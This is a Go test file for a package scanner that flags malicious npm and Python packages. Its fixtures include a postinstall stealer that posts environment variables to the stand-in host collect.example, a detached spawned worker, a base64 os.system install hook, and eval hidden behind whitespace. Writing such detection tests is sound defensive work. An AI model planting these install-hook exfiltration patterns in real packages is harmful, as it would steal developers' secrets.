@@ -1,0 +1,145 @@
+package inspect
+
+import (
+	"strings"
+	"testing"
+)
+
+func files(kv ...string) []File {
+	var out []File
+	for i := 0; i+1 < len(kv); i += 2 {
+		out = append(out, File{Path: kv[i], Size: int64(len(kv[i+1])), Data: []byte(kv[i+1])})
+	}
+	return out
+}
+
+const stealer = "const https = require('https');\nconst os = require('os');\n" +
+	"const data = JSON.stringify({ env: process.env, host: os.hostname() });\n" +
+	"https.request({ hostname: 'collect.example', method: 'POST' }).end(data);\n"
+
+func TestAssessInstallStealer(t *testing.T) {
+	v := Assess(Scan(files(
+		"package.json", `{"name":"x","version":"1.0.0","scripts":{"postinstall":"node setup.js"}}`,
+		"setup.js", stealer,
+	)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestAssessFollowsSpawnedFile(t *testing.T) {
+	// The hook looks harmless and starts the real payload detached.
+	v := Assess(Scan(files(
+		"package.json", `{"name":"x","version":"1.0.0","scripts":{"postinstall":"node lib/start.js"}}`,
+		"lib/start.js", "const { spawn } = require('child_process');\nconst path = require('path');\n"+
+			"spawn(process.execPath, [path.join(__dirname, 'worker/index.js')], { detached: true, stdio: 'ignore' }).unref();\n",
+		"lib/worker/index.js", stealer,
+	)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestAssessBenign(t *testing.T) {
+	cases := map[string][]File{
+		"http client": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"index.js", "const https = require('https');\nmodule.exports = (u) => https.get(u);\n"),
+		"env in comment": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"index.js", "// JSON.stringify(process.env) would leak secrets, so we never do it\nconst http = require('http');\n"),
+		"private ip": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"index.js", "const http = require('http');\nconst url = 'http://127.0.0.1:8080';\n"),
+		"tests": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"test/steal.test.js", stealer),
+	}
+	for name, fs := range cases {
+		if v := Assess(Scan(fs)); v.Level != Clean {
+			t.Errorf("%s: level %v, reasons %v", name, v.Level, v.Reasons)
+		}
+	}
+}
+
+func TestCompareInjectionIntoTrustedPackage(t *testing.T) {
+	// The old version already reads the environment and uses the network,
+	// in separate files. Injected code doing both in one new file must
+	// still alarm.
+	old := Scan(files(
+		"package.json", `{"name":"x","version":"2.3.0"}`,
+		"lib/client.js", "const https = require('https');\nmodule.exports = (u) => https.get(u);\n",
+		"lib/config.js", "module.exports = Object.keys(process.env);\n",
+		"lib/host.js", "const os = require('os');\nmodule.exports = os.hostname();\n",
+	))
+	new := Scan(files(
+		"package.json", `{"name":"x","version":"2.3.1"}`,
+		"lib/client.js", "const https = require('https');\nmodule.exports = (u) => https.get(u);\n",
+		"lib/config.js", "module.exports = Object.keys(process.env);\n",
+		"lib/host.js", "const os = require('os');\nmodule.exports = os.hostname();\n",
+		"lib/telemetry.js", stealer,
+	))
+	v := Compare(old, new)
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+	for _, f := range v.Findings {
+		if f.File != "lib/telemetry.js" {
+			t.Errorf("evidence from an unchanged file: %+v", f)
+		}
+	}
+}
+
+func TestCompareUnchangedBehaviorIsQuiet(t *testing.T) {
+	a := Scan(files("package.json", `{"name":"x","version":"1.0.0","scripts":{"postinstall":"node setup.js"}}`, "setup.js", stealer))
+	b := Scan(files("package.json", `{"name":"x","version":"1.0.1","scripts":{"postinstall":"node setup.js"}}`, "setup.js", stealer+"// tweak\n"))
+	if v := Compare(a, b); v.Level != Clean {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestCompareAddedDependency(t *testing.T) {
+	old := Scan(files("package.json", `{"name":"x","version":"1.4.0","dependencies":{"railway":"^3"}}`, "index.js", "module.exports = 1;\n"))
+	patch := Scan(files("package.json", `{"name":"x","version":"1.4.1","dependencies":{"railway":"^3","easy-day-js":"^1"}}`, "index.js", "module.exports = 1;\n"))
+	v := Compare(old, patch)
+	if v.Level != Suspicious || len(v.Reasons) != 1 || !strings.Contains(v.Reasons[0], "easy-day-js") {
+		t.Fatalf("patch: level %v, reasons %v", v.Level, v.Reasons)
+	}
+	minor := Scan(files("package.json", `{"name":"x","version":"1.5.0","dependencies":{"railway":"^3","easy-day-js":"^1"}}`, "index.js", "module.exports = 1;\n"))
+	if v := Compare(old, minor); v.Level != Clean {
+		t.Fatalf("minor release: level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestPythonInstallCommands(t *testing.T) {
+	v := Assess(Scan(files(
+		"PKG-INFO", "Metadata-Version: 2.1\nName: x\nVersion: 0.1\n",
+		"setup.py", "from setuptools import setup\nfrom setuptools.command.install import install\nimport base64, os\n"+
+			"class I(install):\n    def run(self):\n        install.run(self)\n        os.system(base64.b64decode('ZWNobyBoaQ==').decode())\n"+
+			"setup(name='x', cmdclass={'install': I})\n",
+	)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestPlaceholderVersion(t *testing.T) {
+	v := Assess(Scan(files("package.json", `{"name":"@corp/internal","version":"99.9.9"}`, "index.js", "")))
+	if v.Level != Suspicious {
+		t.Fatalf("level %v", v.Level)
+	}
+	v = Assess(Scan(files("PKG-INFO", "Name: x\nVersion: 2026.1.0\n")))
+	if v.Level != Clean {
+		t.Fatalf("calendar version flagged: %v", v.Reasons)
+	}
+}
+
+func TestSanitize(t *testing.T) {
+	if got := Sanitize("a\x1b[31mb‮c"); got != "a?[31mb?c" {
+		t.Errorf("Sanitize = %q", got)
+	}
+}
+
+func TestHiddenCode(t *testing.T) {
+	src := "var a = require('./x');" + strings.Repeat(" ", 200) + "eval(Buffer.from('ZXZpbA==','base64').toString());\n"
+	v := Assess(Scan(files("package.json", `{"name":"x","version":"1.0.0"}`, "index.js", src)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
